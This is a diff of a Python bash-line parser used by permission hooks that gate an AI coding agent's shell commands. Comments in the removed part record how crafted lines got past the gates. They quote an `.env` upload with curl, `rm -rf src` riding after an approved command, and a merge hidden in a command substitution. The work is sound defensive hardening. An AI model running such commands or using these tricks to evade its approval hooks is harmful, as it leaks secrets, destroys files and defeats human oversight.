@@ -18,72 +18,10 @@ from __future__ import annotations
 
 import functools
 import re
-import shlex
 from typing import Iterator
 
-# The operators bash uses to end one command and start another. `shlex` with
-# `punctuation_chars` emits these as their own tokens, and — the part that matters —
-# leaves them inside a token when they are quoted, so `echo 'a && b'` stays one command.
-# A newline is the other one, and `shlex` reads it as a space: `_one_line` turns each that
-# ends a command into the `;` it is before this ever sees a token.
-_SEPARATORS = {"&&", "||", ";", "|", "|&", "&", ";;", ";&", ";;&",
-              "(", ")", "<(", ">(", "`"}
-
-# The subset that bash requires a command on BOTH sides of. A line ending on one of these —
-# or starting on one — is a SYNTAX ERROR, not a shorter line, and the difference is the
-# whole point: dropping the dangling operator made `make test &&` parse identically to
-# `make test`, so `vouch` approved it and `allow_tool` ended the permission pipeline before
-# Claude Code 2.1.246's own rule ("always require approval for malformed commands with a
-# dangling && or ||") could be applied. A parse this module and the shell disagree about is
-# precisely what must never become a vouch.
-#
-# `;`, `&` and a newline are deliberately NOT here: `ruff check src/ ;` and `sleep 1 &` are
-# valid shell, and refusing them would cost real work to fix nothing.
-_NEEDS_A_FOLLOWER = {"&&", "||", "|", "|&"}
-
-# Shell this tokeniser does not model, and the reason it declines the whole line rather
-# than reading around it. Two families, found the same way and wrong the same way — a
-# confident argv over a line that runs something else entirely.
-#
-# CASE TERMINATORS. `shlex` returns each as one ordinary token:
-#
-#   `a ;; b`                      bash rejects the line; this read `a` with two arguments
-#   `case x in a) echo 1;; esac`  bash accepts it; this read ONE command named `case`
-#
-# SUBSTITUTION AND SUBSHELLS, which is the one that mattered. Measured against the armed
-# merge gate: `gh pr merge 1 --squash` was denied and `FOO=$(gh pr merge 1) echo hi` was
-# ALLOWED, with bash shown to execute the substitution. The program position parsed as
-# `(`, so `runs()` never matched `gh` — and `pullrequest._gh_subcommand` never reached the
-# regex fallback that WOULD have caught it. A session could merge without the founder's
-# `+merge`, which is the whole of decision 0006 walked past.
-#
-# QUOTING IS THE DISCRIMINATOR, and it survives tokenisation: `echo '$(gh pr merge 1)'`
-# keeps the substitution inside ONE token and is still read as text. That is why this is
-# asked of the token stream and never of the raw line — matching text is #76, the defect
-# this module was written to end. The backtick earns its place in `punctuation_chars` for
-# the same reason: unquoted it becomes its own token, quoted it stays inside one. A word
-# that is only a quoted or escaped operator, `';'` or `\(`, is a `_Quoted` word, never one.
-_UNMODELLED = {";;", ";&", ";;&", "(", ")", "<(", ">(", "`"}
-
-# The operators that hand a pipeline's status to the command after them.
-_PIPES = ("|", "|&")
-
-# What `shlex` reads the same as something else, told apart while the line is still text. A
-# word with a quoted or escaped part is a word, whatever its characters: `'>'` is an argument
-# and `';'` ends nothing. A number written against `<` or `>` with nothing between is that
-# redirection's descriptor, which no program receives: bash passes the `5` on in `gh pr merge
-# 5 >out` and not in `gh pr merge 5>out`, measured on bash 5.2, and `shlex` read both as `5`,
-# `>`, `out`. Each is marked by a character `shlex` keeps inside the word, and the word comes
-# back as the str it was with its kind on it, so a reader comparing text reads what it did.
-_QUOTED_MARK = "﷐"
-_DESCRIPTOR_MARK = "﷑"
-
-# A descriptor as bash takes one: digits, or the `{name}` it assigns one to, as a whole word.
-# A quoted or expanded part makes it an argument: `'5'>out` and `5$n>out` pass it on.
-_DESCRIPTOR = re.compile(r"(?<![^\s;&|()<>])(?:\d+|\{[A-Za-z_][A-Za-z0-9_]*\})")
-
-# A redirection's operator, as `shlex` cuts one out of an unquoted run of punctuation.
-_REDIRECTION = re.compile(r"[<>&|]*[<>][<>&|]*")
+# A redirection's operator, as a token of `segments`.
+_REDIRECTION = re.compile(r"[<>&|]*[<>][<>&|]*-?")
 
 
 class _Quoted(str):
@@ -127,279 +65,641 @@ def segments(line: str) -> list[list[str]]:
     return [list(argv) for argv, _ in _linked(line)]
 
 
-# Read ONCE per hook call. Every gate asks its own question of the same line — the pull
-# request gate twice, the staging rule, the history rule, the commit rule, the push gate's
-# verbs, the ceiling and the vouch — and each used to tokenise it afresh: eleven readings of
-# one `git commit`, which is what made a long command cost seconds.
+# Read ONCE per hook call (`parse` is cached): every gate asks its own question of the same line.
 @functools.lru_cache(maxsize=8)
 def _linked(line: str) -> tuple[tuple[tuple[str, ...], str], ...]:
-    """Every command in `line` as written, with the operator that ends it, "" for none.
-
-    A gap the separators leave, as in `a ;; b` or after a trailing `;`, is no command to hand
-    a gate, and is dropped.
-    """
-    try:
-        tokens = _tokens(line)
-    except ValueError:
+    """Every command in `line` as written, with the operator that ends it, "" for none; nothing
+    for a line bash would reject, or one holding what this hands on no argv for (`Line.modelled`):
+    every caller then decides the old way."""
+    read = parse(line)
+    if not read.complete or not read.modelled:
         return ()
-
-    out: list[tuple[tuple[str, ...], str]] = []
-    current: list[str] = []
-    # Whether the separator just seen still owes us a command. Tracked rather than checked
-    # at the end, so `a && && b` and `&& a` are caught for the same reason `a &&` is.
-    owed = False
-    for token in tokens:
-        if not _separates(token):
-            current.append(token)
-            owed = False
-            continue
-        if token in _UNMODELLED or (token in _NEEDS_A_FOLLOWER and not current):
-            return ()
-        if current:
-            out.append((tuple(current), token))
-        current = []
-        owed = token in _NEEDS_A_FOLLOWER
-    if owed:
-        return ()
-    return (*out, (tuple(current), "")) if current else tuple(out)
-
-
-def _separates(token: str) -> bool:
-    """Does this token end a command? A quoted `;` or `|` is an argument like any other."""
-    return token in _SEPARATORS and not isinstance(token, _Quoted)
-
-
-def _tokens(line: str) -> list[str]:
-    text = _marked(_as_shlex_reads(_one_line(_without_substituted_documents(line))))
-    try:
-        words = _lexed(_Lexer, text)
-    except (TypeError, AttributeError):
-        # A Python whose `shlex` builds its token in a way `_Token` does not answer for: the
-        # stock lexer reads the line exactly the same, only in quadratic time.
-        words = _lexed(shlex.shlex, text)
-    return [_typed(word) for word in words]
-
-
-def _as_shlex_reads(text: str) -> str:
-    """`text` with each double-quoted span spelled so `shlex` reads the word bash does: inside one,
-    bash takes the backslash off a `$` and a backtick and drops one before a newline with the
-    newline, where `shlex` keeps both."""
-    return _PIECE.sub(_double_as_bash_reads, text)
-
-
-def _double_as_bash_reads(piece: re.Match) -> str:
-    text = piece.group()
-    if piece.lastgroup != "quoted" or not text.startswith('"'):
-        return text
-    return re.sub(r"\\(.)", lambda pair: pair[1] if pair[1] in "$`" else "" if pair[1] == "\n"
-                  else pair[0], text, flags=re.S)
-
-
-def _marked(text: str) -> str:
-    """`text` with each quoted part and each redirection's descriptor marked for `_typed`.
-
-    A line already carrying either mark cannot be read this way, and is not read at all.
-    """
-    if _QUOTED_MARK in text or _DESCRIPTOR_MARK in text:
-        raise ValueError("the line carries a character its words are marked with")
-    out: list[str] = []
-    at = 0
-    for piece in _PIECE.finditer(text):
-        if piece.lastgroup == "quoted":
-            out.append(text[at:piece.start() + 1] + _QUOTED_MARK)
-            at = piece.start() + 1
-        elif piece.lastgroup == "plain":
-            for found in _DESCRIPTOR.finditer(text, piece.start(), piece.end()):
-                if text[found.end():found.end() + 1] in ("<", ">"):
-                    out.append(text[at:found.end()] + _DESCRIPTOR_MARK)
-                    at = found.end()
-    out.append(text[at:])
-    return "".join(out)
-
-
-def _typed(word: str) -> str:
-    """A word as `shlex` read it, with its mark taken off and its kind put on."""
-    if _DESCRIPTOR_MARK in word:
-        return _Descriptor(word.replace(_DESCRIPTOR_MARK, ""))
-    if _QUOTED_MARK in word:
-        return _Quoted(word.replace(_QUOTED_MARK, ""))
-    return word
-
-
-def _lexed(lexer_class: type, line: str) -> list[str]:
-    # The backtick is added to the default `();<>|&` so an unquoted one is its own token.
-    lexer = lexer_class(line, posix=True, punctuation_chars="();<>|&`")
-    lexer.whitespace_split = True
-    # Comments are `_one_line`'s. `shlex` starts one at a `#` in the MIDDLE of a word, where
-    # bash does not, and reads to the end of the line: `echo a#b && rm -rf src` came back
-    # as `echo a` alone, a read the vouch approved with the deletion riding along.
-    lexer.commenters = ""
-    return list(lexer)
-
-
-# A line cut into the pieces that decide where a command ends: a quoted span, where a
-# newline is data, ANSI-C's `$'…'` and the locale's `$"…"` among them; a backslash escape, where a
-# newline joins two lines into one; a heredoc operator and its delimiter, a whole word with its
-# quotes, after which the next lines are a document and not commands; a comment, which starts
-# only where a word could; a newline; and everything else.
-_PIECE = re.compile(
-    r"""(?P<ansi>\$'(?:\\.|[^'\\])*'?)|(?P<locale>\$"(?:\\.|[^"\\])*"?)"""
-    r"""|(?P<quoted>'[^']*'?|"(?:\\.|[^"\\])*"?)"""
-    r"""|(?P<escape>\\.?)"""
-    r"""|(?P<heredoc><<-?[ \t]*(?:'[^'\n]*'|"(?:\\.|[^"\\\n])*"|\\.|[^\s;&|<>()'"\\])+)"""
-    r"""|(?P<comment>(?<![^\s;&|()<>])#[^\n]*)"""
-    r"""|(?P<newline>\n)"""
-    r"""|(?P<plain><<<|(?:[^'"\\<#\n$]|\$(?!['"]))+|[<#])""",
-    re.S,
-)
-
-# A newline after one of these continues the command instead of ending it.
-_CONTINUED = ("&&", "||", "|", "|&")
-
-# A document read inside `$(…)`: `--body "$(cat <<'EOF' … EOF)"`, the shape nearly every pull
-# request and issue body is written in. The quoted word around it ended at the first `"` in
-# the document, so a body that quoted anything declined the whole line and every reader of it
-# fell back to guessing: an issue quoting `gh pr merge 794` was refused as that merge, and
-# `cd <tree> && gh pr create` was filed on the branch the session stood on (#248). Only the
-# document `cat` prints and nothing else touches: its delimiter is quoted, so bash expands
-# nothing in it, and it is text the command reads, set aside here as `_one_line` sets aside
-# every document it can see. Fed to `sh`, or piped on to one, it is a script that runs, and
-# it stays. It ends where bash ends it: on a line of the delimiter alone, after the tabs `<<-`
-# strips.
-_SUBSTITUTED_DOCUMENT = re.compile(
-    r"(?P<opened>\$\([ \t]*cat[ \t]+<<(?P<dash>-)?[ \t]*(?P<quote>['\"])(?P<tag>\w+)(?P=quote)"
-    r"[ \t]*\n)(?P<document>.*?)(?P<closed>^(?(dash)\t*)(?P=tag)$)",
-    re.S | re.M,
-)
-
-
-def _without_substituted_documents(line: str) -> str:
-    """`line` with the document of each quoted heredoc read inside `$(…)` taken out."""
-    if "<<" not in line:
-        return line
-    return _SUBSTITUTED_DOCUMENT.sub(_set_aside, line)
-
-
-def _set_aside(found: re.Match) -> str:
-    """The heredoc without its document, or as it was when a shell may end it sooner.
-
-    Bash 5.2 ends one at `EOF)`, which is not a line of the delimiter alone, so the match runs
-    on to the next `EOF` and would hide whatever the line runs in between. Left whole, the
-    line is read the old way, which errs towards seeing a command rather than missing one.
-    """
-    if re.search(rf"^[ \t]*{found['tag']}\b", found["document"], re.M):
-        return found[0]
-    return found["opened"] + found["closed"]
-
-
-def _one_line(line: str) -> str:
-    """`line` with each newline that ends a command spelled as the `;` it is, and each
-    heredoc's document taken out.
-
-    `shlex` reads a newline as a space, so every command on a later line became arguments
-    of the first: `git log --oneline` + newline + `curl -X POST https://… -d @.env` was
-    vouched for as a read of the log, `git status` + newline + `rm -rf src` as a status,
-    and `git add -A` on its own line was never seen by the rule about staging everything.
-    A heredoc's lines stay out of it the other way: they are what a command reads, and a
-    script being written that contains `git add -A` is not the session staging anything.
-    """
-    return _read(line)[0]
-
-
-def _read(line: str) -> tuple[str, list[tuple[str, str]]]:
-    """`line` as `_one_line` gives it, and each document it took out, after the operator that
-    opened it: `[("<<'EOF'", "gh pr merge 5\\n")]`."""
-    out: list[str] = []
-    documents: list[tuple[str, str]] = []
-    last = ""
-    for kind, start, end, read in _walked(line):
-        text = _spoken(kind, line[start:end])
-        if kind == "newline":
-            text = " " if last.endswith(_CONTINUED) else " ; "
-            documents.extend((opener, line[at:until]) for opener, at, until, _ in read)
-        out.append(text)
-        last = text.rstrip() or last
-    return "".join(out), documents
-
-
-def _walked(line: str) -> Iterator[tuple[str, int, int, list[tuple[str, int, int, int]]]]:
-    """Each piece of `line` in order, as bash reads it: its kind and span, and after a newline each
-    document bash reads there, as the operator that opened it, where its text starts and ends,
-    and where the line goes on after its delimiter."""
-    opened: list[str] = []
-    at = 0
-    after = ""
-    while at < len(line):
-        piece = _PIECE.match(line, at)
-        kind, start, at = piece.lastgroup, piece.start(), piece.end()
-        # A `#` after an escaped character is in the middle of a word: `a\ #b` is one word.
-        if kind == "comment" and after == "escape":
-            kind, at = "plain", start + 1
-        read: list[tuple[str, int, int, int]] = []
-        if kind == "newline":
-            read = _past_documents(line, at, opened)
-            opened = []
-        elif kind == "heredoc":
-            opened.append(line[start:at])
-        yield kind, start, at, read
-        at = read[-1][3] if read else at
-        after = kind
-
-
-def plain_quoting(line: str) -> str:
-    """`line` as bash reads it, spelled with plain quotes: each `$'…'` and `$"…"` as the quoted
-    text bash makes of it, and each backslash-newline that joins two lines gone, its documents
-    and comments as they were. A reader of the raw line, as the gate on this plugin's state is,
-    read `rm -rf .claude/$'\\x63'laude-bestpractice`, and `claude-best` and `practice` joined by a
-    backslash-newline, as naming nothing."""
-    out: list[str] = []
-    for kind, start, end, read in _walked(line):
-        text = line[start:end]
-        if kind in ("ansi", "locale") or text == "\\\n":
-            text = _spoken(kind, text)
-        elif kind == "quoted" and text.startswith('"'):
-            text = re.sub(r"\\(.)", lambda pair: "" if pair[1] == "\n" else pair[0], text,
-                          flags=re.S)
-        out.append(text + (line[end:read[-1][3]] if read else ""))
-    return "".join(out)
+    return tuple((tuple(command.tokens), command.joint) for command in read.commands
+                 if command.tokens)
 
 
 def heredocs(line: str) -> list[tuple[int, int, int, int]]:
-    """Each heredoc of `line` where bash reads one: where its operator starts and ends, and where
-    its document starts and the line goes on after its delimiter. Not one in quotes or a comment:
-    a pattern over the raw line hid the commands after `echo '<<EOF'` as a document, and the rest
-    of the line after a real one, `> .claude/claude-bestpractice/config.json` among it."""
-    found: list[tuple[int, int, int, int]] = []
-    openers: list[tuple[int, int]] = []
-    for kind, start, end, read in _walked(line):
-        if kind == "heredoc":
-            openers.append((start, end))
-        found.extend((*opener, at, after) for opener, (_, at, _, after) in zip(openers, read))
-        openers = openers if not read else []
-    return found
+    """Each heredoc of `line` where bash reads one: where its operator starts and its delimiter
+    ends, and where its document starts and the line goes on after its delimiter."""
+    return [(found.opened, found.closed, found.at, found.after) for found in parse(line).documents]
 
 
 def comments(line: str) -> list[tuple[int, int]]:
     """Where each comment of `line` starts and ends, where bash reads one: not in quotes, a
-    document or the middle of a word. Its `;` ended a command to a reader that cut the raw line."""
-    return [(start, end) for kind, start, end, _ in _walked(line) if kind == "comment"]
+    document or the middle of a word."""
+    return list(parse(line).comments)
 
 
-def _spoken(kind: str, text: str) -> str:
-    """One piece as `shlex` should read it: a comment and a `\\`-newline gone, an escaped
-    character quoted instead — so a `|` left at the end of the text is always the operator,
-    never the `\\|` that is a character of a word — and `$'…'` and `$"…"` as the plain quotes
-    holding what bash makes of them."""
-    if kind == "comment" or text == "\\\n":
-        return ""
-    if kind == "escape" and len(text) == 2:
-        return "\"'\"" if text[1] == "'" else f"'{text[1]}'"
-    if kind == "ansi":
-        inside = text[2:-1] if text.endswith("'") and len(text) > 2 else text[2:]
-        return "'" + _ansi_decoded(inside).replace("'", "'\"'\"'") + "'"
-    if kind == "locale":
-        return text[1:]
-    return text
+# ---------------------------------------------------------------------------------------------
+# The one model of a shell line (card 0045).
+#
+# Every gate used to read the line its own way: `shlex` with marks put in for quotes and
+# descriptors, a pattern for heredocs, another for substitutions, a third for "a shell word", a
+# map from each word's unquoted text back to how it was typed. Each disagreed with bash somewhere,
+# and every disagreement was a line a gate read one way and bash ran another (reviews of PR #429).
+# This reads the line once, as bash's parser reads it, and hands every reader the same answer:
+# for each simple command its words, each with the text bash's expansions start from and the
+# argument quote removal leaves; its redirections with their targets; each heredoc's document,
+# whether bash expands it, and where it stands; and the text of every command line bash runs
+# inside it (a substitution, a process substitution) as a line of its own. Checked against bash
+# on random lines by tests/test_parsers_agree_with_bash.py.
+
+
+class Word:
+    """One word of a command as bash's parser hands it on.
+
+    `text` is what brace expansion starts from: as typed, each backslash-newline gone and each
+    `$'…'` / `$"…"` as the plain quote bash's parser turns it into. `value` is the argument
+    after quote removal, an expansion whose value is unknown here left as typed. `quoted`: some
+    part was quoted or escaped. `expands`: it holds a parameter, a substitution or a tilde, so
+    what the command receives is not known from the line. `nested`: the command lines its
+    substitutions run."""
+
+    __slots__ = ("text", "value", "quoted", "expands", "nested")
+
+    def __init__(self, text: str, value: str, quoted: bool, expands: bool,
+                 nested: tuple[str, ...]) -> None:
+        self.text, self.value, self.quoted = text, value, quoted
+        self.expands, self.nested = expands, nested
+
+    def __repr__(self) -> str:
+        return f"Word({self.text!r})"
+
+    def spellings(self, budget: list[int] | None = None) -> list[str]:
+        """The arguments bash makes of this word by brace expansion and quote removal."""
+        return brace_expanded(self.text, unquote=True, budget=budget)
+
+
+class Document:
+    """A heredoc: its operator and delimiter as typed, its text, whether bash expands it, and where
+    the operator and the text stand in the line (`after`: where the line goes on)."""
+
+    __slots__ = ("opener", "body", "expands", "opened", "closed", "at", "after")
+
+    def __init__(self, opener: str, body: str, expands: bool, opened: int, closed: int, at: int,
+                 after: int) -> None:
+        self.opener, self.body, self.expands = opener, body, expands
+        self.opened, self.closed, self.at, self.after = opened, closed, at, after
+
+    def nested(self) -> list[str]:
+        """The command lines bash runs inside this document, where it expands one."""
+        return list(_expansions_in(self.body)) if self.expands else []
+
+
+class Redirection:
+    """`2>&1`, `>out`, `<<'EOF'`: the descriptor written against it ("" for none), the operator,
+    and its target word, a heredoc's delimiter included; a heredoc carries its `document`."""
+
+    __slots__ = ("descriptor", "operator", "target", "document")
+
+    def __init__(self, descriptor: str, operator: str, target: Word | None) -> None:
+        self.descriptor, self.operator, self.target = descriptor, operator, target
+        self.document: Document | None = None
+
+    def writes(self) -> bool:
+        """Does it write a file its target names? Not `2>&1` or `>&-`, which name a descriptor."""
+        if self.target is None or ">" not in self.operator:
+            return False
+        if self.operator in (">&", "<&") and (self.target.value.isdigit() or self.target.value == "-"):
+            return False
+        return True
+
+
+class Command:
+    """A simple command: its words, its redirections, the operator after it ("" for none), and its
+    tokens as `segments` hands them on, redirections in place."""
+
+    __slots__ = ("words", "redirections", "joint", "tokens")
+
+    def __init__(self) -> None:
+        self.words: list[Word] = []
+        self.redirections: list[Redirection] = []
+        self.joint = ""
+        self.tokens: list[str] = []
+
+    def argv(self) -> list[str]:
+        """The arguments bash hands the program, quote removal done, before brace expansion."""
+        return [word.value for word in self.words]
+
+    def nested(self) -> list[str]:
+        """The command lines bash runs inside this command's words, targets and documents."""
+        out = [line for word in self.words for line in word.nested]
+        for redirection in self.redirections:
+            out += redirection.target.nested if redirection.target else ()
+            out += redirection.document.nested() if redirection.document else ()
+        return out
+
+
+class Line:
+    """A shell line read: its commands in order, the comments and documents where they stand, and
+    whether bash would read it (`complete`) as this module models it (`modelled`)."""
+
+    __slots__ = ("commands", "comments", "documents", "complete", "modelled")
+
+    def __init__(self) -> None:
+        self.commands: list[Command] = []
+        self.comments: list[tuple[int, int]] = []
+        self.documents: list[Document] = []
+        self.complete = True
+        # False where the line holds what `segments` hands on no argv for: a subshell, a group in
+        # parentheses, a `case` terminator, a substitution or a process substitution outside quotes.
+        self.modelled = True
+
+
+# Bash's control operators and redirections, longest first.
+_OPERATORS = ("&>>", ";;&", "<<<", "<<-", "&&", "||", ";;", ";&", "|&", "&>", "<<", "<>", "<&",
+              ">>", ">&", ">|", ";", "|", "&", "(", ")", "<", ">")
+REDIRECTING = _REDIRECTING = frozenset({"&>>", "<<<", "<<-", "&>", "<<", "<>", "<&", ">>", ">&", ">|", "<", ">"})
+# Each wants a command on both sides; a newline after one continues the line.
+_NEEDS_A_FOLLOWER = frozenset({"&&", "||", "|", "|&"})
+_PIPES = ("|", "|&")
+_ENDS_A_WORD = frozenset(" \t\n;&|()<>")
+_PLAIN_RUN = re.compile(r"[^\\\s;&|()<>'\"$\x60]+")
+_IN_DOUBLE_RUN = re.compile(r"[^\\\"$\x60]+")
+_NAME = re.compile(r"[A-Za-z_][A-Za-z0-9_]*|[0-9]|[@*#?$!-]")
+_DESCRIPTOR = re.compile(r"\d+|\{[A-Za-z_][A-Za-z0-9_]*\}")
+# Past this many nested substitutions a line is read as bash might run anything in it.
+_MAX_DEPTH = 64
+
+
+class _TooDeep(Exception):
+    pass
+
+
+@functools.lru_cache(maxsize=16)
+def parse(line: str) -> Line:
+    """`line` read as bash reads it. Never raises: what bash would reject is `complete = False`."""
+    read = Line()
+    reader = _Reader(line or "", read)
+    try:
+        reader.commands(0, closing=False, depth=0)
+    except _TooDeep:
+        read.complete = False
+    read.documents.sort(key=lambda document: document.opened)
+    return read
+
+
+class _Reader:
+    def __init__(self, text: str, into: Line, documents: list | None = None) -> None:
+        self.text, self.into = text, into
+        self.descriptor = ""
+        self.after = 0
+        # Every document of the line, a substitution's among them: they stand in the same text.
+        self.found = into.documents if documents is None else documents
+
+    def broken(self) -> None:
+        self.into.complete = False
+
+    # -- commands ------------------------------------------------------------------------------
+
+    def commands(self, at: int, closing: bool, depth: int) -> int:
+        """Read commands from `at`; inside a substitution (`closing`) up to the `)` that closes it,
+        returned. Commands are recorded only at the top: a substitution's are read again as a
+        line of their own by whoever asks for it."""
+        if depth > _MAX_DEPTH:
+            raise _TooDeep
+        text, top = self.text, not closing
+        command, pending = Command(), []
+        owed = False
+        parens = cases = 0
+        while at < len(text):
+            char = text[at]
+            if text.startswith("\\\n", at):
+                at += 2
+            elif char in " \t":
+                at += 1
+            elif char == "#":
+                end = text.find("\n", at)
+                end = len(text) if end < 0 else end
+                if top:
+                    self.into.comments.append((at, end))
+                at = end
+            elif char == "\n":
+                at += 1
+                if command.tokens:
+                    self.end(command, ";", top)
+                    command, owed = Command(), False
+                at = self.documents(at, pending, closing)
+                pending = []
+            elif closing and char == ")" and parens == 0 and cases == 0:
+                if owed or (pending and not command.tokens):
+                    self.broken()
+                if command.tokens:
+                    self.end(command, "", top)
+                return at
+            elif char in "<>" and text[at + 1:at + 2] == "(":
+                at = self.word(at, command, depth)
+                owed = False
+            else:
+                operator = next((op for op in _OPERATORS if text.startswith(op, at)), "")
+                if not operator:
+                    at = self.word(at, command, depth)
+                    owed = False
+                    if len(command.words) == 1 and not command.redirections:
+                        cases += {"case": 1, "esac": -1}.get(command.words[0].value, 0)
+                        cases = max(cases, 0)
+                elif operator in _REDIRECTING:
+                    at = self.redirection(at, operator, command, pending, depth)
+                else:
+                    at += len(operator)
+                    if operator in ("(", ")", ";;", ";&", ";;&"):
+                        # A group, a subshell or a `case` branch: its commands are read, and
+                        # `segments` declines the line.
+                        self.into.modelled = False
+                        parens += {"(": 1, ")": -1}.get(operator, 0)
+                        if parens < 0 and not cases:
+                            self.broken()
+                        parens = max(parens, 0)
+                        if command.tokens:
+                            command = self.end(command, operator, top)
+                        owed = False
+                        continue
+                    if not command.tokens:
+                        self.broken()
+                    else:
+                        self.end(command, operator, top)
+                        command = Command()
+                    owed = operator in _NEEDS_A_FOLLOWER
+        if closing:
+            self.broken()
+        if owed:
+            self.broken()
+        if command.tokens:
+            self.end(command, "", top)
+        self.documents(at, pending, closing)
+        return at
+
+    def end(self, command: Command, joint: str, top: bool) -> Command:
+        command.joint = joint
+        if top:
+            self.into.commands.append(command)
+        return Command()
+
+    # -- words ---------------------------------------------------------------------------------
+
+    def word(self, at: int, command: Command, depth: int) -> int:
+        """Read one word from `at` into `command`, a descriptor or an assignment among them."""
+        word, at = self.read_word(at, depth)
+        following = self.text[at:at + 1]
+        if following in ("<", ">") and not word.quoted and not word.expands and \
+                _DESCRIPTOR.fullmatch(word.text) and self.text[at + 1:at + 2] != "(":
+            self.descriptor = word.text
+            return at
+        command.words.append(word)
+        command.tokens.append(_Quoted(word.value) if word.quoted else word.value)
+        return at
+
+    def read_word(self, at: int, depth: int) -> tuple[Word, int]:
+        text = self.text
+        typed: list[str] = []
+        value: list[str] = []
+        nested: list[str] = []
+        flags = {"quoted": False, "expands": False}
+        start = at
+        if text.startswith("~", at):
+            flags["expands"] = True
+        while at < len(text):
+            char = text[at]
+            if char == "\\":
+                if text.startswith("\n", at + 1):
+                    at += 2
+                    continue
+                if at + 1 >= len(text):
+                    typed.append("\\")
+                    value.append("\\")
+                    at += 1
+                    continue
+                typed.append(text[at:at + 2])
+                value.append(text[at + 1])
+                flags["quoted"] = True
+                at += 2
+            elif char in "<>" and at == start and text[at + 1:at + 2] == "(":
+                self.into.modelled = False
+                at = self.substitution(at + 2, typed, value, nested, depth, opened=char + "(")
+                flags["expands"] = True
+            elif char in _ENDS_A_WORD:
+                break
+            elif char == "'":
+                end = text.find("'", at + 1)
+                if end < 0:
+                    self.broken()
+                    end = len(text)
+                typed.append(text[at:end + 1])
+                value.append(text[at + 1:end])
+                flags["quoted"] = True
+                at = end + 1
+            elif char == '"':
+                at = self.double(at + 1, typed, value, nested, depth, flags)
+                flags["quoted"] = True
+            elif char == "$" and text.startswith("'", at + 1):
+                end, decoded = _ansi_quote(text, at + 2)
+                if end > len(text):
+                    self.broken()
+                typed.append(_single_quoted(decoded))
+                value.append(decoded)
+                flags["quoted"] = True
+                at = end
+            elif char == "$" and text.startswith('"', at + 1):
+                at = self.double(at + 2, typed, value, nested, depth, flags)
+                flags["quoted"] = True
+            elif char in "$\x60":
+                if not self.dollar(at, typed, value, nested, depth, flags):
+                    typed.append(char)
+                    value.append(char)
+                    at += 1
+                else:
+                    if char == "`" or text.startswith("$(", at):
+                        self.into.modelled = False
+                    at = self.after
+            else:
+                run = _PLAIN_RUN.match(text, at)
+                piece = run.group() if run else char
+                if "=~" in piece or ":~" in piece:
+                    flags["expands"] = True
+                typed.append(piece)
+                value.append(piece)
+                at += len(piece)
+        return Word("".join(typed), "".join(value), flags["quoted"], flags["expands"],
+                    tuple(nested)), at
+
+    def double(self, at: int, typed: list[str], value: list[str], nested: list[str], depth: int,
+               flags: dict) -> int:
+        """Read the inside of a double-quoted span from `at`; just past its closing quote."""
+        text = self.text
+        typed.append('"')
+        while at < len(text):
+            char = text[at]
+            if char == '"':
+                typed.append('"')
+                return at + 1
+            if char == "\\":
+                following = text[at + 1:at + 2]
+                if following == "\n":
+                    at += 2
+                    continue
+                if following and following in '$\x60"\\':
+                    typed.append("\\" + following)
+                    value.append(following)
+                    at += 2
+                    continue
+                typed.append("\\")
+                value.append("\\")
+                at += 1
+            elif char in "$\x60" and self.dollar(at, typed, value, nested, depth, flags):
+                at = self.after
+            elif char in "$\x60":
+                typed.append(char)
+                value.append(char)
+                at += 1
+            else:
+                run = _IN_DOUBLE_RUN.match(text, at)
+                typed.append(run.group())
+                value.append(run.group())
+                at = run.end()
+        self.broken()
+        return at
+
+    def dollar(self, at: int, typed: list[str], value: list[str], nested: list[str], depth: int,
+               flags: dict) -> bool:
+        """Read an expansion at `at` (`$(…)`, `$((…))`, a backquote, `${…}`, `$name`) into the
+        word, its end in `self.after`; False where the `$` is a character."""
+        text = self.text
+        if text[at] == "\x60":
+            end, body = _backquoted(text, at + 1)
+            if end > len(text):
+                self.broken()
+            nested.append(body)
+            piece = text[at:end]
+        elif text.startswith("$((", at) and _arithmetic_end(text, at + 3) is not None:
+            end = _arithmetic_end(text, at + 3)
+            nested.extend(_expansions_in(text[at + 3:end - 2]))
+            piece = text[at:end]
+        elif text.startswith("$(", at):
+            inner = []
+            end = self.substitution(at + 2, inner, [], nested, depth, opened="$(")
+            piece = "".join(inner)
+        elif text.startswith("${", at):
+            end = _braced_end(text, at + 2)
+            if end > len(text):
+                self.broken()
+            nested.extend(_expansions_in(text[at + 2:end - 1], braced=True))
+            piece = text[at:end]
+        else:
+            name = _NAME.match(text, at + 1)
+            if not name:
+                return False
+            end = name.end()
+            piece = text[at:end]
+        flags["expands"] = True
+        typed.append(piece)
+        value.append(piece)
+        self.after = min(end, len(text))
+        return True
+
+    def substitution(self, at: int, typed: list[str], value: list[str], nested: list[str],
+                     depth: int, opened: str) -> int:
+        """Read the command line of a substitution opened at `at` up to its `)`; just past it."""
+        inner = _Reader(self.text, Line(), self.found)
+        end = inner.commands(at, closing=True, depth=depth + 1)
+        if not inner.into.complete or end >= len(self.text):
+            self.broken()
+        nested.append(self.text[at:end])
+        piece = opened + self.text[at:end + 1]
+        typed.append(piece)
+        value.append(piece)
+        return min(end + 1, len(self.text))
+
+    # -- redirections and documents ------------------------------------------------------------
+
+    def redirection(self, at: int, operator: str, command: Command, pending: list,
+                    depth: int) -> int:
+        text = self.text
+        descriptor, self.descriptor = self.descriptor, ""
+        opened = at
+        at += len(operator)
+        while at < len(text) and (text[at] in " \t" or text.startswith("\\\n", at)):
+            at += 2 if text[at] == "\\" else 1
+        if at >= len(text) or text[at] in _ENDS_A_WORD:
+            self.broken()
+            target = None
+        else:
+            target, at = self.read_word(at, depth)
+        redirection = Redirection(descriptor, operator, target)
+        command.redirections.append(redirection)
+        if descriptor:
+            command.tokens.append(_Descriptor(descriptor))
+        command.tokens.append(operator)
+        if target is not None:
+            command.tokens.append(_Quoted(target.value) if target.quoted else target.value)
+        if operator in ("<<", "<<-") and target is not None:
+            pending.append((redirection, opened, at))
+        return at
+
+    def documents(self, at: int, pending: list, closing: bool) -> int:
+        """Read the document of each heredoc in `pending`, from `at`; where the line goes on."""
+        text = self.text
+        for redirection, opened, closed in pending:
+            delimiter = redirection.target
+            expands = not delimiter.quoted
+            tabs = redirection.operator == "<<-"
+            start = at
+            end = after = len(text)
+            line_at = at
+            while line_at < len(text):
+                newline = text.find("\n", line_at)
+                stop = len(text) if newline < 0 else newline
+                logical = text[line_at:stop]
+                # In a document bash expands, a backslash-newline joins the next line on.
+                while expands and _ends_escaped(text, stop) and stop < len(text):
+                    newline = text.find("\n", stop + 1)
+                    stop = len(text) if newline < 0 else newline
+                    logical = text[line_at:stop]
+                compared = logical.lstrip("\t") if tabs else logical
+                if compared == delimiter.value:
